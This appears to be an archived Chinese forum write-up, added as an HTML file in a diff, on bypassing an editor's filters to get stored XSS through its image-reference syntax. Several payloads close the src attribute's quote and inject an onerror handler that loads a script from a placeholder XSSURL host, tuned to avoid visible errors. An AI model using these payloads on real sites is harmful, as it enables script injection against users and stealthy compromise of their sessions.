@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>一处图片引用功能导致的XSS</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>一处图片引用功能导致的XSS</h1>
+
+<div class="meta">
+
+作者：Se7en哟
+
+<br>
+
+发布时间：2019-12-05 00:58:17
+
+<br>
+
+浏览：6042
+
+&nbsp;&nbsp;
+
+评论：20
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">一处图片引用功能导致的XSS</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2019-12-05 00:58:17</span>
+<span class="meta_comments"><a href="articles-54126.html#comments">20</a></span>
+                        <span class="meta_author"><a href="members-profile-12494.html" title="Se7en哟" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Se7en哟</a></span>
+                        <span class="meta_eyes">6042</span>
+                        <span class="meta_thumbs_up">5</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h1>山重水复疑无路</h1>
+<p><strong></strong></p>
+<h2>0x01 初步测试</h2>
+<p>一开始尝试XSS，发现程序有过滤，提交均显示Tags are not permitted，最后测出来的是过滤 &lt; ，不过滤 &gt;</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1912/191205004320391146e48d2237.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1912/191205004320391146e48d2237.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>因为提示速度特别快，猜测前端有一层检测。然后尝试绕过前端检测，burp拦截正常提交的内容，替换xss payload后发送，结果自动跳转回首页，由此发现程序后端也有内容检测，这里直接xss暂时行不通。</p>
+<p>查看编辑器的其他功能：</p>
+<p>图片上传：
+可上传aspx（其他可能解析后缀均已尝试），不能解析并跳转至首页。
+可上传html并解析，这种方式构造的xss通常需要主动攻击，且攻击时易被管理员察觉到异常，暂不考虑。</p>
+<p>表情功能：没什么可利用的。</p>
+<h1>柳暗花明又一村</h1>
+<p>当看到编辑器提示的 img 外部图片引用方式时引起了我的注意，这里感觉可以操作一下：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1912/191205004336b458d512272e2e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1912/191205004336b458d512272e2e.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>0x02 正常测试</h2>
+<p>先来看下正常引用方式时前端的显示，链接被带入到src中（logo前文字涉及域名，打码）：</p>
+<pre><code>[img|XSSURL|xxxxx Logo]</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1912/1912050043402b5d5fd28c488f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1912/1912050043402b5d5fd28c488f.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>0x03 带入payload</h2>
+<p>把xss payload 放在链接的位置再看一下：</p>
+<pre><code>常规的payload：
+&lt;img src=x onerror=s=createElement('script');body.appendChild(s);s.src='XSSURL';&gt;
+构造的payload：
+[img|x onerror=s=createElement('script');body.appendChild(s);s.src='XSSURL';|xxxxx Logo]</code></pre>
+<p>提交后审查元素发现为如下显示：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1912/1912050043a434aa8eedca86a4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1912/1912050043a434aa8eedca86a4.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>0x04 尝试闭合</h2>
+<p>尝试闭合 x 处的双引号，让 onerror 逃逸出来：</p>
+<pre><code>[img|x" onerror=s=createElement('script');body.appendChild(s);s.src='XSSURL';|hello] </code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1912/1912050044fb49833c9b4c240d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1912/1912050044fb49833c9b4c240d.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>这里提交后发现payload并没有执行成功，仔细看发现程序输出时分别在 onerror= 和 ; 后面加了双引号。</p>
+<h2>0x05 闭合成功</h2>
+<p>一开始想的直接给个 &gt; 让它闭合，虽然成功加载了，但是页面显示会有错误，这样十分容易被发现倪端，不够完美。</p>
+<pre><code>[img|x" onerror=s=createElement('script');body.appendChild(s);s.src='XSSURL';&gt;|hello]</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1912/1912050044b3404a312c1582ec.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1912/1912050044b3404a312c1582ec.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>这里换个思路通过闭合掉 ; 后面的双引号，显示效果如下：</p>
+<pre><code>[img|x" onerror=s=createElement('script');body.appendChild(s);s.src='XSSURL';"|hello]</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1912/191205004434bcb3e55e3609cf.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1912/191205004434bcb3e55e3609cf.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>最终在没有任何错误内容显示的情况下成功执行了xss payload:</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1912/1912050045a1fc796535c02a8d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1912/1912050045a1fc796535c02a8d.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>自评TCV=1</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/24/94_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12494.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">Se7en哟</span></a><span class="posts">32篇文章</span><span class="posts">509篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">男的</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
